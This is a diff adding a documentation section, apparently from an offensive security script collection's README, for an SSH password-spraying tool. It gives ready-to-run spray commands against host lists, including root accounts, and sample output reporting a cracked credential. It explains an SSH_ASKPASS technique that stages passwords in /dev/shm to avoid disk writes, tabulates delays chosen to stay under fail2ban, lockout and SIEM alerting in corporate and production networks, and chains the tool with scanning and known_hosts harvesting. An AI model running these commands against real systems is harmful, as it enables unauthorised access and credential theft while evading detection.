@@ -101,3 +101,66 @@ nc -lvnp 9001 > /tmp/received.sh
 # Machine A — send
 bash tcp_transfer.sh send /tmp/scan.sh 192.168.56.200 9001
 ```
+
+---
+
+### `ssh_spray.sh` — SSH password spray
+
+**ATT&CK:** T1110.003 — Brute Force: Password Spraying
+
+SSH password spray across a host list using `SSH_ASKPASS` — no `sshpass` or `expect` required. Pre-checks port 22 via `/dev/tcp/` before attempting each host. Stops at the first valid credential per host to minimize lockout risk.
+
+```bash
+# Single user, password file
+bash ssh_spray.sh -l root -P passwords.txt -H hosts.txt
+
+# Single password across user list (classic spray)
+bash ssh_spray.sh -L users.txt -p Summer2024! -H hosts.txt -d 30 -o creds.txt
+
+# Single credential check
+bash ssh_spray.sh -l admin -p P@ssw0rd -H hosts.txt
+```
+
+**Output:**
+```
+[*] SSH spray — 1 user(s) × 347 password(s) × 12 host(s)
+[!] No delay — use -d 30+ in production to avoid fail2ban
+
+[*] Spraying: 10.10.10.20
+[+] VALID: root : Acero2024 @ 10.10.10.20
+[*] 10.10.10.25: port 22 closed — skipping
+
+[*] Spray complete — 1 valid credential(s) found
+```
+
+**How it works (SSH_ASKPASS):**
+
+A tiny helper script is written to `/dev/shm` (in-memory, no disk write) that `printf`s the password. SSH reads it when `DISPLAY` is set and no controlling TTY is present. `setsid` detaches from the TTY to trigger the `SSH_ASKPASS` mechanism:
+
+```bash
+SSH_ASKPASS="/dev/shm/.ssh_askXXX" \
+SSH_ASKPASS_REQUIRE=force \
+DISPLAY=:0 \
+setsid ssh -o PasswordAuthentication=yes -o PubkeyAuthentication=no \
+    "$user@$host" exit
+```
+
+Exit code 0 = success, 255 = connection error (skips remaining passwords), 1 = wrong credential.
+
+**Delay recommendation by environment:**
+
+| Environment | Recommended `-d` | Reason |
+|-------------|-----------------|--------|
+| Lab / CTF | 0 | No fail2ban or IDS |
+| Corporate internal | 30–60s | fail2ban default = 5 failures in 10 min |
+| Production / hardened | 300s+ | Strict lockout + SIEM alerting |
+
+**Chain with other scripts:**
+```bash
+# Build host list from known_hosts + tcp scan
+bash ssh_harvest.sh -q | grep "known_hosts" > /tmp/kh.txt   # known hosts
+bash ../recon/tcp_scan.sh -p 22 192.168.1 > /tmp/ssh_hosts.txt
+
+# Spray
+bash ssh_spray.sh -l root -P /tmp/passwords.txt -H /tmp/ssh_hosts.txt -d 30 -o /tmp/creds.txt
+```
